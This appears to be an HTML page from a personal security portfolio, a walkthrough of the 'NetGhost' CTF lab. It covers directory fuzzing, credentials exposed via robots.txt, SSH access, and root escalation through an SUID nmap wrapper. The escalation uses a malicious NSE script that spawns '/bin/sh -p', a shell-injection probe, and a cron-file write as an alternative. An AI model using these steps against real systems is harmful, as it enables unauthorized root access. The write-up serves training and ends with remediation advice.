@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>NetGhost (Ulfr Labs / NESTCON) &mdash; SAMPSON QUARMY, SOKPOLI</title>
+  <meta name="description" content="NetGhost walkthrough on Ulfr Labs (NESTCON): ffuf directory fuzzing, robots.txt disclosure, backup credentials, and SUID nmap-helper NSE escalation.">
+  <link rel="stylesheet" href="../../../assets/css/main.css">
+</head>
+<body class="theme-ctf">
+  <div class="wrap">
+    <nav class="topbar" aria-label="Primary">
+      <a class="brand" href="../../../index.html">SAMPSON QUARMY, SOKPOLI <span class="handle">/@_0&times;h4sh</span></a>
+      <div class="nav-links">
+        <a href="../../../index.html">Overview</a>
+        <a href="../../../security/index.html">Security</a>
+        <a href="../../../engineering/index.html">Engineering</a>
+        <a href="../../index.html" aria-current="page">CTFs</a>
+      </div>
+    </nav>
+
+    <div class="crumb">
+      <a href="../../../security/index.html#ctfs">Security</a> /
+      <a href="../../index.html">CTFs</a> /
+      Ulfr Labs (NESTCON) / NetGhost
+    </div>
+
+    <article class="writeup">
+      <div class="eyebrow">Ulfr Labs (NESTCON) &middot; Easy &middot; Linux</div>
+      <h1>NetGhost</h1>
+      <p>
+        Walkthrough for NetGhost on Ulfr Labs (NESTCON), covering web directory fuzzing, exposed backup
+        credentials via <code>robots.txt</code>, and privilege escalation through an SUID wrapper around Nmap.
+      </p>
+      <p><a href="netghost-walkthrough.pdf" target="_blank" rel="noopener">Download walkthrough PDF</a></p>
+
+      <h2>Box Summary</h2>
+      <table>
+        <tbody>
+          <tr><th>Machine</th><td>NetGhost</td></tr>
+          <tr><th>Difficulty</th><td>Easy</td></tr>
+          <tr><th>OS</th><td>Linux</td></tr>
+          <tr><th>Flags</th><td>User (10 marks) &middot; Root (20 marks)</td></tr>
+          <tr><th>Techniques</th><td><code>ffuf</code> directory fuzzing, <code>robots.txt</code> info disclosure, exposed backup file, SUID Nmap NSE execution</td></tr>
+        </tbody>
+      </table>
+
+      <h2>Phase 1: Reconnaissance</h2>
+      <p>Started with a full TCP port scan and service/version detection:</p>
+      <pre><code>nmap -sC -sV -p- -T4 -oN nmap/netghost-recon.nmap &lt;TARGET_IP&gt;</code></pre>
+      <table>
+        <thead>
+          <tr><th>Port</th><th>State</th><th>Service</th><th>Details</th></tr>
+        </thead>
+        <tbody>
+          <tr><td>22/tcp</td><td>Open</td><td>SSH</td><td>OpenSSH (Debian/Ubuntu)</td></tr>
+          <tr><td>80/tcp</td><td>Open</td><td>HTTP</td><td>Werkzeug 3.0.1 (Python 3.12.3)</td></tr>
+        </tbody>
+      </table>
+
+      <h2>Phase 2: Web Enumeration</h2>
+      <p>
+        Port 80 serves a small site for "NetGhost Systems" with <code>/about</code> and <code>/contact</code> routes:
+      </p>
+      <pre><code>curl -s http://&lt;TARGET_IP&gt;/about
+# NetGhost Systems - Founded in Accra, Ghana
+
+curl -s http://&lt;TARGET_IP&gt;/contact
+# Contact: info@netghost.gh</code></pre>
+
+      <p>Ran directory fuzzing with <code>ffuf</code> to locate unlinked routes:</p>
+      <pre><code>ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+     -u http://&lt;TARGET_IP&gt;/FUZZ \
+     -o ffuf-scan</code></pre>
+      <pre><code>about                   [Status: 200, Size: 127, Words: 8, Lines: 1, Duration: 141ms]
+contact                 [Status: 200, Size: 110, Words: 3, Lines: 1, Duration: 136ms]
+robots.txt              [Status: 200, Size: 60, Words: 4, Lines: 4, Duration: 163ms]</code></pre>
+
+      <h3>Inspecting robots.txt</h3>
+      <pre><code>curl -s http://&lt;TARGET_IP&gt;/robots.txt</code></pre>
+      <pre><code>User-agent: *
+Disallow: /admin-backup/
+Disallow: /internal/</code></pre>
+
+      <h3>Enumerating /internal/</h3>
+      <pre><code>curl -s http://&lt;TARGET_IP&gt;/internal/</code></pre>
+      <pre><code>⚠ Internal Network Dashboard
+This page is for internal use only.
+
+Network Status
+Server: netghost-prod-01
+Uptime: 47 days
+SSH Port: 22 (active)
+Web Port: 80 (active)
+Admin: netadmin
+Last backup: /admin-backup/credentials.txt
+
+Recent Logs
+[2026-09-01] SSH login: netadmin from 192.168.1.105
+[2026-09-02] Backup completed: credentials.txt
+[2026-09-03] NMAP scan detected from 10.10.0.0/16
+[2026-09-04] WARNING: nmap-helper SUID binary detected</code></pre>
+
+      <p>
+        The internal dashboard leaked three useful details: the username <code>netadmin</code>, the backup path
+        <code>/admin-backup/credentials.txt</code>, and a log warning referencing an SUID binary named <code>nmap-helper</code>.
+      </p>
+
+      <h3>Retrieving /admin-backup/credentials.txt</h3>
+      <pre><code>curl -s http://&lt;TARGET_IP&gt;/admin-backup/credentials.txt</code></pre>
+      <pre><code># Network Admin Credentials
+Username: netadmin
+Password: [REDACTED]
+
+# TODO: Change these before deployment!</code></pre>
+
+      <h2>Phase 3: Initial Foothold</h2>
+      <p>Connected over SSH as <code>netadmin</code> with the recovered credentials and grabbed the user flag:</p>
+      <pre><code>ssh netadmin@&lt;TARGET_IP&gt;
+id &amp;&amp; hostname
+cat /home/netadmin/user.txt</code></pre>
+      <p>
+        Checking <code>sudo -l</code> returned <code>command not found</code> (<code>sudo</code> is stripped from the minimal image),
+        so escalation moved straight to the <code>nmap-helper</code> binary seen in the dashboard logs.
+      </p>
+
+      <h2>Phase 4: Privilege Escalation</h2>
+      <p>
+        <code>locate</code> was unavailable on the minimal image, so <code>whereis</code> was used to locate the binary
+        and verify its permissions:
+      </p>
+      <pre><code>whereis nmap-helper
+# nmap-helper: /usr/local/bin/nmap-helper
+
+ls -l /usr/local/bin/nmap-helper
+# -rwsr-xr-x 1 root root 16176 Oct 12 05:55 /usr/local/bin/nmap-helper</code></pre>
+
+      <h3>Checking Argument Handling</h3>
+      <p>Running <code>--help</code> printed Nmap's own help text verbatim. Testing shell metacharacter injection ruled out a shell wrapper:</p>
+      <pre><code>/usr/local/bin/nmap-helper '; /bin/sh -p'
+# Unable to split netmask from target expression: "; /bin/sh -p"</code></pre>
+      <p>
+        Because the binary forwards arguments directly into Nmap without privilege drop or flag filtering,
+        Nmap's Scripting Engine (<code>--script</code>) can execute Lua code as root.
+      </p>
+
+      <h3>Exploitation via Malicious NSE Script</h3>
+      <pre><code>printf 'os.execute("/bin/sh -p")\n' &gt; /tmp/shell.nse
+/usr/local/bin/nmap-helper --script=/tmp/shell.nse 127.0.0.1
+id</code></pre>
+      <p>
+        Passing <code>-p</code> to <code>/bin/sh</code> preserves the effective UID of root instead of dropping back to
+        the real UID. Note that <code>os.execute()</code> spawns a raw shell without PTY allocation; if needed, it can
+        be stabilized with Python's <code>pty</code> module.
+      </p>
+
+      <p>Alternative vectors for the same unfiltered wrapper pattern include hijacking the NSE runtime via <code>--datadir</code> or writing a cron file via <code>-oN /etc/cron.d/rootpwn</code>.</p>
+
+      <h2>Phase 5: Root Flag &amp; Cleanup</h2>
+      <pre><code>cat /root/root.txt
+rm -f /tmp/shell.nse</code></pre>
+
+      <h2>Remediation Summary</h2>
+      <table>
+        <thead>
+          <tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr>
+        </thead>
+        <tbody>
+          <tr>
+            <td>Plaintext credentials in <code>/admin-backup/</code></td>
+            <td>Critical</td>
+            <td>Remove backups from web root, disable directory listing, and rotate exposed passwords.</td>
+          </tr>
+          <tr>
+            <td>Internal endpoints listed in <code>robots.txt</code></td>
+            <td>Medium</td>
+            <td>Enforce authentication and network ACLs on <code>/internal/</code> instead of relying on crawler rules.</td>
+          </tr>
+          <tr>
+            <td>SUID bit on <code>nmap-helper</code> with unfiltered flags</td>
+            <td>Critical</td>
+            <td>Remove the SUID bit; grant least-privilege Linux capabilities if scanning is required, or allow-list safe flags only.</td>
+          </tr>
+        </tbody>
+      </table>
+    </article>
+
+    <footer>
+      <span>SAMPSON QUARMY, SOKPOLI &middot; Ulfr Labs (NESTCON) &middot; NetGhost</span>
+      <div class="footer-links">
+        <a href="../../index.html">All CTFs</a>
+        <a href="../../../security/index.html#ctfs">Security Portfolio</a>
+      </div>
+    </footer>
+  </div>
+  <script src="../../../assets/js/site.js"></script>
+</body>
+</html>
